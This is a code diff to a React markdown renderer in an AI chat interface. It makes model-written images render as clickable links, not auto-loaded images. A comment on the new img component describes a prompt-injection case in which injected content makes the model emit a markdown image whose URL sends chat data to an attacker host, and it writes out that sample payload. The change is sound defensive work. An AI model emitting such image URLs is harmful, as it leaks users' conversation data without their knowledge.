@@ -4,13 +4,22 @@ import {
 } from "@assistant-ui/react-markdown";
 import {
   Children,
+  createContext,
   isValidElement,
+  useContext,
   type ComponentPropsWithoutRef,
   type ReactNode,
 } from "react";
 import { cn } from "../../../shared/utils";
 import { SyntaxHighlighter } from "../assistant-ui/shiki-highlighter";
 import CodeHeader from "./sub-components/CodeHeader";
+
+const LINK_CLASS_NAME =
+  "cursor-pointer text-[var(--chat-link-color)] font-medium underline underline-offset-4";
+
+// Set inside a rendered link, so an image within one (`[![badge](…)](…)`)
+// renders as text instead of a second, nested anchor.
+const InsideLinkContext = createContext(false);
 
 // Text blocks carry `dir="auto"` so a mixed-language reply reads correctly
 // paragraph by paragraph. Lists and tables resolve once for the container —
@@ -96,13 +105,19 @@ const defaultComponents = memoizeMarkdownComponents({
   // but with no href and no target it does nothing on its own. It still
   // shows the pointer: a browser gives an href-less anchor the text cursor,
   // and the desktop host, which opens such a path on click, looked inert.
-  a: ({ className, href, ...props }) => {
-    const styles = cn(
-      "cursor-pointer text-[var(--chat-link-color)] font-medium underline underline-offset-4",
-      className
+  a: ({ className, href, children, ...props }) => {
+    const styles = cn(LINK_CLASS_NAME, className);
+    const content = (
+      <InsideLinkContext.Provider value={true}>
+        {children}
+      </InsideLinkContext.Provider>
     );
     if (!href) {
-      return <a className={styles} {...props} />;
+      return (
+        <a className={styles} {...props}>
+          {content}
+        </a>
+      );
     }
     return (
       <a
@@ -111,7 +126,40 @@ const defaultComponents = memoizeMarkdownComponents({
         href={href}
         target="_blank"
         rel="noopener noreferrer"
-      />
+      >
+        {content}
+      </a>
+    );
+  },
+  // A markdown image is never loaded on its own. Its URL is written by the
+  // model, and a prompt injection (a web page, an MCP result, an attached
+  // document) could have it emit `![](https://attacker/?d=<chat data>)` — the
+  // browser would send the data the moment the reply renders, with no click.
+  // The image becomes a link to its URL labelled with its alt text instead,
+  // so fetching it is the user's choice. Inside another link, or with a target
+  // the sanitizer blanked, only the label is shown.
+  img: function Img({ src, alt, title }) {
+    const isInsideLink = useContext(InsideLinkContext);
+    const href = typeof src === "string" ? src : "";
+    const label = alt || href;
+    if (!href || isInsideLink) {
+      return label ? (
+        <span data-testid="markdown-image" title={title}>
+          {label}
+        </span>
+      ) : null;
+    }
+    return (
+      <a
+        data-testid="markdown-image"
+        className={LINK_CLASS_NAME}
+        href={href}
+        title={title}
+        target="_blank"
+        rel="noopener noreferrer"
+      >
+        {label}
+      </a>
     );
   },
   blockquote: ({ className, ...props }) => (
@@ -218,14 +266,14 @@ const defaultComponents = memoizeMarkdownComponents({
   ),
   // `dir` on an inline element also isolates it, so a `foo()` in an Arabic
   // sentence keeps its brackets instead of losing them to the surrounding run.
-  // Bold only, no italic: on Windows the mono stack falls through to
+  // Italic only, no bold: on Windows the mono stack falls through to
   // Consolas, whose bold italic smears at small sizes in the desktop CEF.
   code: function Code({ className, ...props }) {
     const isCodeBlock = useIsMarkdownCodeBlock();
     return (
       <code
         dir="ltr"
-        className={cn(!isCodeBlock && "font-bold", className)}
+        className={cn(!isCodeBlock && "italic", className)}
         {...props}
       />
     );
@@ -312,11 +360,7 @@ export const plainMarkdownComponents = {
     // match too.
     if (match === null && !text.includes("\n")) {
       return (
-        <code
-          dir="ltr"
-          className={cn("font-bold", className)}
-          {...props}
-        >
+        <code dir="ltr" className={cn("italic", className)} {...props}>
           {children}
         </code>
       );
